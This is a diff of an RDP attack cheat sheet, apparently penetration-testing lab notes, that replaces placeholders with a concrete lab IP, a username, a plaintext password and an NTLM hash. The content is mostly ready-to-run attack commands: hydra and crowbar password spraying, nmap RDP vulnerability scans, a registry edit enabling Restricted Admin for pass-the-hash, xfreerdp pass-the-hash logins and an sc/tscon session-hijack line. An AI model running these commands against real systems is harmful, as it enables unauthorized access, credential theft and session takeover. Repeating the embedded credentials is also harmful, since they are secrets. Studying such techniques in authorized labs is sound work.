@@ -23,10 +23,10 @@ Exploit weak credentials to gain interactive GUI access, leverage "Restricted Ad
 
 ```bash
 # Nmap Service & Version Detection
-nmap -p 3389 --script rdp-enum-encryption,rdp-vuln-ms12-020,rdp-ntlm-info <TARGET_IP> -oA rdp_enum
+nmap -p 3389 --script rdp-enum-encryption,rdp-vuln-ms12-020,rdp-ntlm-info 172.16.5.25 -oA rdp_enum
 
 # Hydra Brute Force (Slow/Noisy)
-hydra -L users.txt -p 'Password123!' rdp://<TARGET_IP> -t 4
+hydra -L users.txt -p 'Password123!' rdp://172.16.5.25 -t 4
 ```
 
 ## Manual
@@ -35,10 +35,10 @@ hydra -L users.txt -p 'Password123!' rdp://<TARGET_IP> -t 4
 
 ```bash
 # xfreerdp (Modern, preferred)
-xfreerdp /v:<TARGET_IP> /u:admin /p:password /cert-ignore
+xfreerdp /v:172.16.5.25 /u:admin /p:password /cert-ignore
 
 # rdesktop (Legacy)
-rdesktop -u admin -p password <TARGET_IP>
+rdesktop -u admin -p password 172.16.5.25
 ```
 
 > [!CHECK]  
@@ -104,10 +104,10 @@ echo -e "administrator\nadmin\nuser\nguest" > users.txt
 
 ```bash
 # Crowbar (Optimized for RDP)
-crowbar -b rdp -s <TARGET_IP>/32 -U users.txt -c 'Spring2024!'
+crowbar -b rdp -s 172.16.5.25/32 -U users.txt -c 'Spring2024!'
 
 # Hydra (Use low threads)
-hydra -L users.txt -p 'Spring2024!' rdp://<TARGET_IP> -t 4 -W 3
+hydra -L users.txt -p 'Spring2024!' rdp://172.16.5.25 -t 4 -W 3
 ```
 
 > [!WARNING]  
@@ -136,7 +136,7 @@ reg query HKLM\System\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin
 reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
 
 # Connect with Hash
-xfreerdp /v:<TARGET_IP> /u:<USER> /pth:<NTLM_HASH> /cert-ignore
+xfreerdp /v:172.16.5.25 /u:forend /pth:2b576acbe6bcfda7294d6bd18041b8fe /cert-ignore
 ```
 
 ---
@@ -228,13 +228,13 @@ RDP ATTACKS
 
 |Goal|Command|
 |---|---|
-|Connect|`xfreerdp /v:<IP> /u:<USER> /p:<PASS> /cert-ignore`|
-|Spray Creds|`crowbar -b rdp -s <IP> -U users.txt -c 'Pass123'`|
+|Connect|`xfreerdp /v:172.16.5.25 /u:forend /p:Klmcargo2 /cert-ignore`|
+|Spray Creds|`crowbar -b rdp -s 172.16.5.25 -U users.txt -c 'Pass123'`|
 |List Sessions|`query user`|
 |Hijack Session|`sc create svc binpath= "cmd /k tscon <ID> /dest:rdp-tcp#0"`|
 |Enable PtH|`reg add ... /v DisableRestrictedAdmin /d 0x0`|
-|PtH Connect|`xfreerdp /v:<IP> /u:<USER> /pth:<HASH>`|
-|Nmap Scan|`nmap -p 3389 --script rdp-* <IP>`|
+|PtH Connect|`xfreerdp /v:172.16.5.25 /u:forend /pth:<HASH>`|
+|Nmap Scan|`nmap -p 3389 --script rdp-* 172.16.5.25`|
 
 ---
 
